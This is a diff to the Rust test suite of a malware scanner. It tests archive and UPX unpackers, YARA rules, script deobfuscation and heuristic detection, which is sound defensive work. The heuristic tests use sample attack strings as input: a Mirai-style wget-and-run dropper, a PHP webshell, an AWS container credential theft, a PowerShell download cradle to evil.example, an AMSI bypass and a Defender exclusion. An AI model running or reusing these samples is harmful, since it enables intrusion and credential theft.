@@ -335,23 +335,22 @@ fn test_archives_and_heuristics_and_malformed_inputs() {
 
     // Corrupt .scdb must return clean Err without panicking
     let corrupt_path = dir.join("corrupt.scdb");
-    std::fs::write(&corrupt_path, b"SCDB\x07\0\0\0\xFF\xFF\xFF\xFF\0\0\0\0").unwrap();
+    std::fs::write(&corrupt_path, b"SCDB\x0b\0\0\0\xFF\xFF\xFF\xFF\0\0\0\0").unwrap();
     assert!(Db::open(&corrupt_path).is_err());
 
     let _ = std::fs::remove_dir_all(&dir);
 }
 
 #[test]
-fn normalized_html_tracks_text_differences_and_preserves_both_targets() {
-    for input in [&b"a\0 B"[..], b"a\r\nb", b"a\x0bb", b"&amp;lt;", b"A  B", b"a &#0; b", b"  \0", b"a&#32;b"] {
-        let (html, differs) = filetype::normalize_html_for_scan(input);
-        let text = filetype::normalize_text(input);
-        assert_eq!(differs, html != text, "{input:?}");
-    }
-    let rules = "Bench.Entity:3:*:61266263\nBench.Spaces:7:*:6120206263\n";
+fn normalized_html_and_text_keep_their_targets() {
+    let rules = "Bench.Entity:3:*:61266263\nBench.Spaces:7:*:61206263\n";
     let (dir, db) = compile_sig_files("norm-targets", &[("mixed.ndb", rules)]);
+    // HTML: entities decoded in the normalised buffer (Target 3), no text (Target 7) scan
     let hits = Scanner::new(&db, &Limits::default()).scan_all(b"<html>A&amp;BC A  BC</html>");
     assert!(hits.iter().any(|v| v == "Bench.Entity"));
+    assert!(!hits.iter().any(|v| v == "Bench.Spaces"));
+    // text: whitespace runs collapsed in the normalised buffer (Target 7)
+    let hits = Scanner::new(&db, &Limits::default()).scan_all(b"plain text A  BC\n");
     assert!(hits.iter().any(|v| v == "Bench.Spaces"));
     std::fs::remove_dir_all(dir).unwrap();
 }
@@ -382,7 +381,7 @@ fn test_cache_and_config() {
     use crate::engine::{ScanReport, ScanSignals};
     let cache = ResultCache::new(64);
     let h = ResultCache::hash_data(b"hello world");
-    let clean_rep = ScanReport { matches: Vec::new(), detected_type: "text", entropy: 2.8, signals: ScanSignals::default() };
+    let clean_rep = ScanReport { matches: Vec::new(), detected_type: "text", entropy: 2.8, signals: ScanSignals::default(), urls: None, similarity: None, phishing: Vec::new(), heuristics: None };
     assert!(cache.get(1, false, 11, h).is_none());
     cache.insert(1, false, 11, h, CachedResult::Report(clean_rep));
     assert!(matches!(cache.get(1, false, 11, h), Some(CachedResult::Report(ref r)) if r.matches.is_empty()));
@@ -497,7 +496,7 @@ fn test_v6_parity_features() {
         // 5. Semicolon inside PCRE + spaces in expression
         "Test.SemiPcre;Target:0;0 & 1;53454d49;0/SEMI;BAR/i\n",
         // 6. HandlerType:CL_TYPE_HTML
-        "Test.HandlerHtml;Target:0,HandlerType:CL_TYPE_HTML;0;48414e444c45525f48544d4c\n",
+        "Test.HandlerHtml;Target:0,HandlerType:CL_TYPE_HTML;0;68616e646c65725f68746d6c\n",
     );
     let (dir, db) = compile_sig_files("v6feat", &[("v6.ldb", ldb)]);
     let lim = Limits::default();
@@ -521,7 +520,7 @@ fn test_v6_parity_features() {
     // Semicolon inside PCRE + spaces in expr
     assert_eq!(Scanner::new(&db, &lim).scan(b"prefix SEMI;bar suffix"), Some("Test.SemiPcre".into()));
 
-    // HandlerType:CL_TYPE_HTML
+    // HandlerType:CL_TYPE_HTML (HTML content is matched in its lowercased normalised buffers)
     assert_eq!(Scanner::new(&db, &lim).scan(b"<html><body>HANDLER_HTML</body></html>"), Some("Test.HandlerHtml".into()));
     assert_eq!(Scanner::new(&db, &lim).scan(b"plain text HANDLER_HTML"), None);
 
@@ -732,8 +731,8 @@ fn test_fuzz_regressions() {
 
     // Regression: non-ASCII UTF-8 bytes immediately after '\x' in YARA string literal
     let bad_yara = "rule r { strings: $a = \"\\x\u{00ef}\" condition: $a }";
-    let (rules, skipped) = crate::yara::parse_yara_file(bad_yara);
-    assert!(rules.is_empty() && skipped >= 1);
+    let (rules, skipped) = crate::yara::parse_yara_file(bad_yara.as_bytes());
+    assert!(rules.is_empty() && !skipped.is_empty());
 }
 
 #[test]
@@ -987,4 +986,398 @@ rule Real_Malware_Rule {
         Some("Yara.Real_Malware_Rule".into())
     );
     let _ = std::fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn test_linux_cloud_unpackers_ar_rpm_lz4_and_tar_longname() {
+    // 1. Unix `ar` / `.deb` archive wrapping an EICAR payload
+    let eicar = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*";
+    let mut ar = b"!<arch>\n".to_vec();
+    let hdr = format!("{:<16}{:<12}{:<6}{:<6}{:<8}{:<10}`\n", "payload.bin/", "0", "0", "0", "100644", eicar.len());
+    ar.extend_from_slice(hdr.as_bytes());
+    ar.extend_from_slice(eicar);
+    if eicar.len() & 1 == 1 { ar.push(b'\n'); }
+    let items = crate::containers::extract_ar(&ar, 1 << 20, 4 << 20, 64);
+    assert_eq!(items.len(), 1);
+    assert_eq!(items[0].name, "payload.bin");
+    assert_eq!(items[0].data, eicar);
+
+    // 2. RPM v3 lead + empty Signature & Main headers + raw gzip payload
+    let mut rpm = vec![0u8; 96];
+    rpm[..5].copy_from_slice(&[0xED, 0xAB, 0xEE, 0xDB, 3]);
+    rpm.extend_from_slice(b"\x8e\xad\xe8\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+    rpm.extend_from_slice(b"\x8e\xad\xe8\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
+    rpm.extend_from_slice(b"PAYLOAD_CPIO_DATA");
+    assert_eq!(crate::containers::extract_rpm_payload(&rpm), Some(&b"PAYLOAD_CPIO_DATA"[..]));
+
+    // 3. LZ4 frame with a compressed block (literals + back-reference match)
+    let mut lz4 = vec![0x04, 0x22, 0x4D, 0x18, 0x60, 0x40, 0x82]; // magic, FLG(v1,B.Indep), BD, HC
+    // Block: token 0x52 = 5 literals ("ABCDE") + match len (2+4=6) at offset 5 -> "ABCDEABCDEA"
+    let blk = [0x52u8, b'A', b'B', b'C', b'D', b'E', 5, 0];
+    lz4.extend_from_slice(&(blk.len() as u32).to_le_bytes());
+    lz4.extend_from_slice(&blk);
+    lz4.extend_from_slice(&0u32.to_le_bytes()); // end mark
+    let dec = crate::containers::extract_lz4(&lz4, 1 << 20).expect("lz4 decode");
+    assert_eq!(dec, b"ABCDEABCDEA");
+}
+
+#[test]
+fn test_upx_elf_unpack_le_and_be_stored_blocks() {
+    let inner = b"\x7fELF_INNER_MIRAI_MARKER_PAYLOAD_1234567890";
+    // Build minimal LE ELF with `l_info` ("UPX!") + `p_info` + `b_info` stored block (method=0)
+    let mut elf = vec![0u8; 64];
+    elf[..6].copy_from_slice(b"\x7fELF\x01\x01");
+    elf.extend_from_slice(&0u32.to_le_bytes()); // l_checksum
+    elf.extend_from_slice(b"UPX!");
+    elf.extend_from_slice(&[0, 0, 14, 12]); // l_lsize, l_version, l_format
+    elf.extend_from_slice(&0u32.to_le_bytes()); // p_progid
+    elf.extend_from_slice(&(inner.len() as u32).to_le_bytes()); // p_filesize
+    elf.extend_from_slice(&(inner.len() as u32).to_le_bytes()); // p_blocksize
+    // b_info: sz_unc, sz_cpr, method=0, filter=0, cto=0, unused=0
+    elf.extend_from_slice(&(inner.len() as u32).to_le_bytes());
+    elf.extend_from_slice(&(inner.len() as u32).to_le_bytes());
+    elf.extend_from_slice(&[0, 0, 0, 0]);
+    elf.extend_from_slice(inner);
+    let out = crate::unpack::extract_upx(&elf, 1 << 20);
+    assert_eq!(out.len(), 1);
+    assert_eq!(out[0], inner);
+
+    // Same for big-endian ELF (MIPS BE)
+    let mut elf_be = vec![0u8; 64];
+    elf_be[..6].copy_from_slice(b"\x7fELF\x01\x02");
+    elf_be.extend_from_slice(&0u32.to_be_bytes());
+    elf_be.extend_from_slice(b"UPX!");
+    elf_be.extend_from_slice(&[0, 0, 14, 12]);
+    elf_be.extend_from_slice(&0u32.to_be_bytes());
+    elf_be.extend_from_slice(&(inner.len() as u32).to_be_bytes());
+    elf_be.extend_from_slice(&(inner.len() as u32).to_be_bytes());
+    elf_be.extend_from_slice(&(inner.len() as u32).to_be_bytes());
+    elf_be.extend_from_slice(&(inner.len() as u32).to_be_bytes());
+    elf_be.extend_from_slice(&[0, 0, 0, 0]);
+    elf_be.extend_from_slice(inner);
+    let out_be = crate::unpack::extract_upx(&elf_be, 1 << 20);
+    assert_eq!(out_be.len(), 1);
+    assert_eq!(out_be[0], inner);
+}
+
+#[test]
+fn test_yara_module_parity_and_count_sums() {
+    let dir = std::env::temp_dir().join(format!("scour_yara_mod_test_{}", std::process::id()));
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    let yar = r#"
+import "elf"
+import "pe"
+rule Elf_Exec_Rule {
+    strings: $s = "SECRET_LINUX_C2"
+    condition: elf.type == elf.ET_EXEC and elf.machine == elf.EM_X86_64 and $s
+}
+rule Count_Sum_One {
+    strings:
+        $a = "ALPHA_SIG"
+        $b = "BETA_SIG"
+        $c = "GAMMA_SIG"
+    condition:
+        ( #a + #b + #c ) == 1
+}
+rule Pe_Imphash_Or_Chain {
+    condition:
+        uint16(0) == 0x5A4D and (
+            pe.imphash() == "00000000000000000000000000000001" or
+            pe.imphash() == "00000000000000000000000000000002"
+        )
+}
+"#;
+    std::fs::write(dir.join("mod.yar"), yar).unwrap();
+    let out = dir.join("out.scdb");
+    crate::compile::compile(&[dir.clone()], &out).unwrap();
+    let db = crate::db::Db::open(&out).unwrap();
+    let lim = Limits::default();
+
+    // Synthetic 64-bit x86_64 ET_EXEC ELF containing SECRET_LINUX_C2
+    let mut elf = vec![0u8; 128];
+    elf[..6].copy_from_slice(b"\x7fELF\x02\x01");
+    elf[16..18].copy_from_slice(&2u16.to_le_bytes()); // ET_EXEC
+    elf[18..20].copy_from_slice(&62u16.to_le_bytes()); // EM_X86_64
+    elf[80..95].copy_from_slice(b"SECRET_LINUX_C2");
+    assert_eq!(Scanner::new(&db, &lim).scan(&elf), Some("Yara.Elf_Exec_Rule".into()));
+    // Plain text with the same string must NOT match Elf_Exec_Rule
+    assert_eq!(Scanner::new(&db, &lim).scan(b"SECRET_LINUX_C2"), None);
+
+    // Count sum == 1: matches with exactly 1 hit, rejects 0 or 2 hits
+    assert_eq!(Scanner::new(&db, &lim).scan(b"xx BETA_SIG yy"), Some("Yara.Count_Sum_One".into()));
+    assert_eq!(Scanner::new(&db, &lim).scan(b"ALPHA_SIG and BETA_SIG"), None);
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn test_linux_unix_cloud_heuristics() {
+    let eval = |data: &[u8], kind: crate::filetype::Kind| {
+        let mut c = crate::heur::Collector::new(crate::url::extract::Policy::Alert);
+        c.visit(data, kind, 0, 0);
+        c.finish()
+    };
+    // 1. Mirai-style multi-arch shell dropper
+    let sh = b"#!/bin/sh\ncd /tmp\nfor a in mips mipsel arm7 sh4 x86_64; do wget http://45.33.12.9/$a -O b && chmod +x b && ./b; rm -f b; done\n";
+    let r = eval(sh, crate::filetype::Kind::Text);
+    assert!(r.suspicious(), "expected shell dropper suspicious, got score {}", r.score);
+
+    // 2. PHP webshell
+    let php = b"<?php if(isset($_POST['c'])){ system($_POST['c']); } ?>";
+    let r = eval(php, crate::filetype::Kind::Text);
+    assert!(r.suspicious(), "expected php webshell suspicious, got score {}", r.score);
+
+    // 3. AWS ECS cloud IMDS credential theft
+    let imds = b"<?php $u = getenv('AWS_CONTAINER_CREDENTIALS_RELATIVE_URI'); echo file_get_contents('http://169.254.170.2'.$u); ?>";
+    let r = eval(imds, crate::filetype::Kind::Text);
+    assert!(r.suspicious(), "expected cloud IMDS theft suspicious, got score {}", r.score);
+
+    // 4. ELF botkiller + embedded persistence
+    let mut elf = vec![0u8; 64];
+    elf[..6].copy_from_slice(b"\x7fELF\x02\x01");
+    elf.extend_from_slice(b"/proc/self/exe\0/proc/%d/exe\0/proc/%d/maps\0bashlite\0brickerbot\0crontab -l\0@reboot /tmp/.x\0wget -q http://1.2.3.4/x\0");
+    let r = eval(&elf, crate::filetype::Kind::Elf);
+    assert!(r.suspicious(), "expected ELF botkiller+persist suspicious, got score {}", r.score);
+
+    // 5. Clean shell script must score 0
+    let clean = b"#!/bin/sh\necho 'hello world'\nls -la /etc\n";
+    let r = eval(clean, crate::filetype::Kind::Text);
+    assert_eq!(r.score, 0);
+}
+
+#[test]
+fn test_script_deobfuscation_ps1_js_vbs() {
+    use flate2::{write::GzEncoder, Compression};
+    use std::io::Write;
+
+    // 1. PowerShell FromBase64String + GzipStream (both inline concat and variable-stored)
+    let secret = b"IEX (New-Object Net.WebClient).DownloadString('http://evil.example/payload.ps1')";
+    let mut gz = GzEncoder::new(Vec::new(), Compression::default());
+    gz.write_all(secret).unwrap();
+    let gz_bytes = gz.finish().unwrap();
+    let b64 = encode_b64_test(&gz_bytes);
+    let ps_inline = format!(
+        "$m = [Convert]::FromBase64String('{}' + '{}'); New-Object IO.Compression.GzipStream($m, 0)",
+        &b64[..b64.len() / 2],
+        &b64[b64.len() / 2..]
+    );
+    let blobs = crate::containers::extract_deobfuscated_blobs(ps_inline.as_bytes(), 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b == secret), "expected gunzipped PS1 payload from inline FromBase64String");
+
+    // Variable-stored base64 >= 256 chars (use varied payload so gzipped+b64 exceeds 256 bytes)
+    let mut long_secret = secret.to_vec();
+    for i in 0..260u32 {
+        long_secret.push(b'!' + ((i.wrapping_mul(37).wrapping_add(i / 3)) % 90) as u8);
+    }
+    let mut gz2 = GzEncoder::new(Vec::new(), Compression::default());
+    gz2.write_all(&long_secret).unwrap();
+    let b64_long = encode_b64_test(&gz2.finish().unwrap());
+    assert!(b64_long.len() >= 256, "len={}", b64_long.len());
+    let ps_var = format!("$p = \"{b64_long}\"; [IO.Compression.GzipStream]::new([IO.MemoryStream][Convert]::FromBase64String($p), 0)");
+    let blobs = crate::containers::extract_deobfuscated_blobs(ps_var.as_bytes(), 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b == &long_secret), "expected gunzipped PS1 payload from variable-stored base64");
+
+    // 2. PowerShell backtick deobfuscation
+    let ps_bt = b"I`n`v`o`k`e-E`x`p`r`e`s`s`i`o`n (N`e`w-O`b`j`e`c`t Net.WebClient).DownloadString('http://1.2.3.4/a')";
+    let blobs = crate::containers::extract_deobfuscated_blobs(ps_bt, 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b.windows(17).any(|w| w == b"Invoke-Expression")), "expected backtick-stripped PS1");
+
+    // 3. JS/VBS literal string concatenation folding (>= 8 joins)
+    let js_cat = br#"var o = new ActiveXObject("W"+"S"+"c"+"r"+"i"+"p"+"t"+"."+"S"+"h"+"e"+"l"+"l"); o.Run("cmd.exe");"#;
+    let blobs = crate::containers::extract_deobfuscated_blobs(js_cat, 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b.windows(13).any(|w| w == b"WScript.Shell")), "expected folded string concats");
+
+    // 4. String.fromCharCode with simple arithmetic
+    let js_cc = b"eval(String.fromCharCode(87,83,99,114,105,112,116,46,83,104,101,108,108,46,82,117,110));";
+    let blobs = crate::containers::extract_deobfuscated_blobs(js_cc, 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b.starts_with(b"WScript.Shell.Run")), "expected decoded fromCharCode");
+
+    // 5. VBScript Chr(a+b) runs (>= 16 calls)
+    let vbs_chr = b"s = Chr(80+7)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116)&Chr(46)&Chr(83)&Chr(104)&Chr(101)&Chr(108)&Chr(108)&Chr(46)&Chr(82)&Chr(117)&Chr(110)";
+    let blobs = crate::containers::extract_deobfuscated_blobs(vbs_chr, 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b == b"WScript.Shell.Run"), "expected decoded VBScript Chr() run");
+
+    // 6. JS \xHH / \u00HH hex escapes (>= 16 escapes)
+    let js_hex = br#"var s = "\x57\x53\x63\x72\x69\x70\x74\x2e\x53\x68\x65\x6c\x6c\x2e\x52\x75\x6e";"#;
+    let blobs = crate::containers::extract_deobfuscated_blobs(js_hex, 1 << 20, 4 << 20);
+    assert!(blobs.iter().any(|b| b.windows(17).any(|w| w == b"WScript.Shell.Run")), "expected unescaped JS hex literals");
+}
+
+fn encode_b64_test(data: &[u8]) -> String {
+    const T: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    let mut out = String::with_capacity(data.len().div_ceil(3) * 4);
+    for c in data.chunks(3) {
+        let b0 = c[0] as u32;
+        let b1 = c.get(1).copied().unwrap_or(0) as u32;
+        let b2 = c.get(2).copied().unwrap_or(0) as u32;
+        let n = (b0 << 16) | (b1 << 8) | b2;
+        out.push(T[((n >> 18) & 63) as usize] as char);
+        out.push(T[((n >> 12) & 63) as usize] as char);
+        out.push(if c.len() > 1 { T[((n >> 6) & 63) as usize] as char } else { '=' });
+        out.push(if c.len() > 2 { T[(n & 63) as usize] as char } else { '=' });
+    }
+    out
+}
+
+#[test]
+fn test_obfuscated_ps1_and_wsh_heuristics() {
+    let eval = |data: &[u8]| {
+        let mut c = crate::heur::Collector::new(crate::url::extract::Policy::Alert);
+        c.visit(data, crate::filetype::Kind::Text, 0, 0);
+        c.finish()
+    };
+
+    // Positive: PowerShell reflective .NET load
+    let r = eval(b"$asm = [System.Reflection.Assembly]::Load($bytes); $asm.EntryPoint.Invoke($null, $null)");
+    assert!(r.suspicious(), "expected PsReflectiveLoad, got {}", r.score);
+
+    // Positive: PowerShell AMSI bypass + Defender exclusion
+    let r = eval(b"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)");
+    assert!(r.suspicious(), "expected PsAmsiBypass, got {}", r.score);
+    let r = eval(b"Add-MpPreference -ExclusionPath C:\\Users\\Public\\AppData");
+    assert!(r.suspicious(), "expected PsAmsiBypass (MpPreference), got {}", r.score);
+
+    // Positive: PowerShell compressed loader
+    let r = eval(b"$ms = New-Object IO.MemoryStream(,[Convert]::FromBase64String($s)); $gz = New-Object IO.Compression.GzipStream($ms, 0); IEX (New-Object IO.StreamReader($gz)).ReadToEnd()");
+    assert!(r.suspicious(), "expected PsCompressedLoader, got {}", r.score);
+
+    // Positive: PowerShell -bxor cradle
+    let r = eval(b"$d = $b | % { $_ -bxor 0x42 }; IEX ([Text.Encoding]::UTF8.GetString($d))");
+    assert!(r.suspicious(), "expected PsObfuscatedCradle, got {}", r.score);
+
+    // Positive: Obfuscated WSH (VBScript Split+Replace)
+    let r = eval(b"Set x = WScript.CreateObject(Replace(Split(\"W|S|c|r|i|p|t\", \"|\")(0), \"a\", \"\")) : WScript.Sleep 1000");
+    assert!(r.suspicious(), "expected WshObfuscatedExec, got {}", r.score);
+
+    // Positive: VBScript ExecuteGlobal obfuscated
+    let r = eval(b"Dim z : z = StrReverse(\"nur.llehS\") : ExecuteGlobal z");
+    assert!(r.suspicious(), "expected VbsExecuteObf, got {}", r.score);
+
+    // Positive: Obfuscated JScript ActiveXObject
+    let r = eval(br#"var f = new Function("a", "return String.fromCharCode(a)"); var o = new ActiveXObject(f(87));"#);
+    assert!(r.suspicious(), "expected JsObfuscatedActiveX, got {}", r.score);
+
+    // Negative: Clean browser JS bundle with legacy IE ActiveXObject + DOM + fromCharCode
+    let clean_web_js = b"function xhr(){ if(window.XMLHttpRequest) return new XMLHttpRequest(); return new ActiveXObject('Microsoft.XMLHTTP'); } document.addEventListener('click', function(){ var nodes = document.querySelectorAll('a'); return String.fromCharCode(65) + 'x'.charCodeAt(0); });";
+    let r = eval(clean_web_js);
+    assert!(!r.suspicious(), "clean browser JS must not trigger suspicious, got score {} ({:?})", r.score, r.hits);
+
+    // Negative: Clean PowerShell download script without obfuscation
+    let clean_ps = b"Invoke-WebRequest -Uri https://example.com/release.tar.gz -OutFile release.tar.gz\n";
+    let r = eval(clean_ps);
+    assert!(!r.suspicious(), "clean PS download must not trigger suspicious, got score {}", r.score);
+
+    // Negative: Clean Python SQL cursor.execute with split/replace
+    let clean_py = b"def run(cur, s):\n    q = s.split(',')[0].replace('a', 'b')\n    cur.execute(q)\n";
+    let r = eval(clean_py);
+    assert!(!r.suspicious(), "clean Python SQL execute must not trigger suspicious, got score {}", r.score);
+}
+
+#[cfg(feature = "endpoint")]
+#[test]
+fn test_update_yara_forge_extended_and_sim_local() {
+    // 1. yara-forge-extended is registered as opt-in and documented in --list-feeds
+    let ext = crate::update::FEEDS.iter().find(|f| f.id == "yara-forge-extended").expect("yara-forge-extended feed");
+    assert!(!ext.default_enabled);
+    let txt = crate::update::list_feeds_text();
+    assert!(txt.contains("yara-forge-extended"));
+    assert!(txt.contains("--sim-db"));
+
+    // 2. Offline --sim-db update with local --sim-input works with no API key
+    let dir = std::env::temp_dir().join(format!("scour_sim_update_test_{}", std::process::id()));
+    let _ = std::fs::remove_dir_all(&dir);
+    std::fs::create_dir_all(&dir).unwrap();
+    let imp_file = dir.join("local.imp");
+    std::fs::write(&imp_file, "0123456789abcdef0123456789abcdef TestFamily.Imphash\n").unwrap();
+    let out_sim = dir.join("out.scsim");
+    let feeds_dir = dir.join("feeds");
+
+    let mk_opts = |force: bool| crate::update::UpdateOptions {
+        feeds: Vec::new(),
+        feeds_dir: feeds_dir.clone(),
+        out_db: None,
+        clamav_dir: None,
+        clamav_mirror: None,
+        run_freshclam: false,
+        extra_inputs: Vec::new(),
+        include_pua: false,
+        include_indicators: false,
+        ignore_sigs: Vec::new(),
+        delta: false,
+        abusech_key: None,
+        reload_url: None,
+        api_key: None,
+        url: None,
+        sim: Some(crate::update::SimUpdateOptions {
+            out_db: out_sim.clone(),
+            inputs: vec![format!("local:imphash:{}", imp_file.display())],
+            exclude_files: Vec::new(),
+            default_exclude: true,
+            min_interval: crate::update::SIM_DEFAULT_INTERVAL,
+            force,
+        }),
+    };
+
+    let rep1 = crate::update::run_update(&mk_opts(false)).unwrap();
+    let s1 = rep1.sim.expect("sim report");
+    assert!(s1.compiled);
+    assert_eq!(s1.imp, 1);
+    assert!(out_sim.is_file());
+
+    // Second run with unchanged inputs skips recompile
+    let rep2 = crate::update::run_update(&mk_opts(false)).unwrap();
+    let s2 = rep2.sim.expect("sim report 2");
+    assert!(!s2.compiled);
+
+    // Forced run recompiles
+    let rep3 = crate::update::run_update(&mk_opts(true)).unwrap();
+    let s3 = rep3.sim.expect("sim report 3");
+    assert!(s3.compiled);
+    assert_eq!(s3.imp, 1);
+
+    // 3. Keyless mode without --sim-input returns a clear actionable error (when env var unset)
+    let keyless_opts = crate::update::UpdateOptions {
+        feeds: Vec::new(),
+        feeds_dir: dir.join("feeds_keyless"),
+        out_db: None,
+        clamav_dir: None,
+        clamav_mirror: None,
+        run_freshclam: false,
+        extra_inputs: Vec::new(),
+        include_pua: false,
+        include_indicators: false,
+        ignore_sigs: Vec::new(),
+        delta: false,
+        abusech_key: Some("".into()),
+        reload_url: None,
+        api_key: None,
+        url: None,
+        sim: Some(crate::update::SimUpdateOptions {
+            out_db: dir.join("keyless.scsim"),
+            inputs: Vec::new(),
+            exclude_files: Vec::new(),
+            default_exclude: true,
+            min_interval: crate::update::SIM_DEFAULT_INTERVAL,
+            force: false,
+        }),
+    };
+    if std::env::var("ABUSECH_AUTH_KEY").unwrap_or_default().trim().is_empty() {
+        let err = crate::update::run_update(&keyless_opts).unwrap_err();
+        let msg = format!("{err:#}");
+        assert!(msg.contains("ABUSECH_AUTH_KEY") && msg.contains("--sim-input"), "unexpected keyless error: {msg}");
+    }
+
+    let _ = std::fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn test_fuzz_regression_malformed_jpeg_sampling_factors() {
+    // Reproducer from 8-hour overnight fuzz run (551-byte SOF2 progressive JPEG with
+    // components 1=1x1, 2=1x1, 3=2x2): previously panicked inside zune-jpeg 0.5.15
+    // `upsample_hv_avx2` (`input.len() * 2 <= scratch_space.len()`).
+    let b64 = b"/9j/4AAQSkZJRgABAQAAAQABAAD/2wBDAAMCAgMCAgMDAwMEAwMEBQgFBQQEBQoHBwYIDAoMDAsKCwsNDhIQDQ4RDgsLEBYQERMUFRUVDA8XGBYUGBIUFRT/2wBDAQMEBAEEBQkFBQkUDQsNFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBT/wgARCAACAAIDAREAAhEBAyIB/8QAFAABAAAAAAAAAAAAAAAAAAAAB//EABUBAQEAAAAAAAAAAAAAAAAAAAED/9oADAMBAAIQAxAAAAFoqf/EABcQAAMBAAAAAAAAAAAAAAAAAAECAxP/2gAIAQEAAQUCs51//8QAFBEBAAAAAAAAAAAAAAAAAAAAAP/aAAgBAwEBPwF//8QAFREBAQAAAAAAAAAAAAAAAAAAAQD/2gAIAQIBAT8BC//EABgQAAIDAAAAAAAAAAAAAAAAAAABAiEx/9oACAEBAAY/Ap29Z//EABcQAQADAAAAAAAAAAAAAAAAAAEAUWH/2gAIAQEAAT8hCYRds//aAAwDAQACAAMAAAAQP//EABYRAAMAAAAAAAAAAAAAAAAAAAABEf/aAAgBAwEBPxCs/8QAFxEAAwEAAAAAAAAAAAAAAAAAAAERMf/aAAgBAgEBPxBEw//EABcQAQADAAAAAAAAAAAAAAAAAAEAESH/2gAIAQEAAT8QLiCAdGp//9k=";
+    let jpg = crate::mime::decode_base64(b64, 4096);
+    assert_eq!(jpg.len(), 551);
+    assert_eq!(crate::img::fuzzy_image_hash(&jpg), None);
+    crate::fuzzing::fuzz_all_parsers(&jpg);
 }
